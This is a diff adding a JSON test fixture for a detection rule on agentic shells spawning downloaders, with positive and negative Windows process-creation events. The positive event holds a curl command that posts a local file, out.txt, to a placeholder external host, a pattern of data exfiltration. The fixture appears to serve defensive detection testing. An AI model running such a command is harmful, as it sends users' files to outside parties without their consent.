@@ -1,0 +1,27 @@
+{
+ "agentic_shell_spawns_downloader": {
+  "positive": [
+   {
+    "timestamp": "2026-11-17T10:00:00Z",
+    "EventID": 1,
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "Image": "C:\\Windows\\System32\\curl.exe",
+    "CommandLine": "curl -d @out.txt https://hook.example.test"
+   }
+  ],
+  "negative": [
+   {
+    "timestamp": "2026-11-17T10:00:00Z",
+    "EventID": 1,
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "Image": "C:\\Windows\\System32\\curl.exe"
+   },
+   {
+    "timestamp": "2026-11-17T10:00:01Z",
+    "EventID": 1,
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "Image": "C:\\Windows\\System32\\whoami.exe"
+   }
+  ]
+ }
+}
